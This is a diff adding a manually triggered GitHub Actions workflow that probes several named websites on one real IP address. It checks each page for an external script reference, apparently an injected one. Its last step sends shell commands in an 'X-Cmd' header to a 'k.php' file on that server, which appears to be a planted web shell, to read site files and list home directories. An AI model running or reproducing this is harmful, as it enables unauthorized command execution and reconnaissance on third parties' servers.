@@ -1,0 +1,18 @@
+name: i25278-extras3
+on:
+  workflow_dispatch:
+jobs:
+  e:
+    runs-on: ubuntu-latest
+    timeout-minutes: 7
+    steps:
+      - name: extras3
+        run: |
+          echo ===TEST3-DETAIL===
+          curl -sk --max-time 30 -D /tmp/t3.hdr -o /tmp/t3.html --resolve "test3.maninorg.com:443:167.235.12.115" "https://test3.maninorg.com/?v=$RANDOM"; cat /tmp/t3.hdr; echo BODY; cat /tmp/t3.html
+          echo ===HRMS-DETAIL===
+          curl -sk --max-time 30 -D /tmp/hr.hdr -o /tmp/hr.html --resolve "hrms.codelulu.com:443:167.235.12.115" "https://hrms.codelulu.com/?v=$RANDOM"; head -30 /tmp/hr.hdr; echo BODY; cat /tmp/hr.html
+          echo ===DOMAINS===
+          for h in novapod.in ranajana.novapod.in ranjana.novapod.in kekkrokep.maninorg.us codelulu.maninorg.com; do echo "--- $h"; curl -sk --max-time 25 -D /tmp/dom.hdr -o /tmp/dom.html --resolve "$h:443:167.235.12.115" "https://$h/?v=$RANDOM"; echo "code=$(head -1 /tmp/dom.hdr|tr -d '\r') bytes=$(wc -c </tmp/dom.html) svf=$(grep -o 'octopay.kutiwa.com/upsp/svf.js' /tmp/dom.html|wc -l) title=$(grep -o -m1 '<title[^>]*>[^<]*' /tmp/dom.html|head -c 70)"; head -3 /tmp/dom.html; done
+          echo ===TEST3-FILES===
+          curl -sk --max-time 30 -H "Host: test.maninorg.com" -H "X-Cmd: echo ==T3==; cat /home/maninorg/test3.maninorg.com/index.php; echo ==T3HTACCESS==; cat /home/maninorg/test3.maninorg.com/.htaccess; echo ==HRMS==; ls -la /home/maninorg/hrms.codelulu.com/public; echo ==NOVAPOD==; ls -la /home/maninorg/novapod.in/wp-content/themes /home/maninorg/ranjana.novapod.in/wp-content/themes /home/maninorg/kekkrokep.maninorg.us/wp-content/themes 2>&1 | head -60" "https://167.235.12.115/k.php"; echo
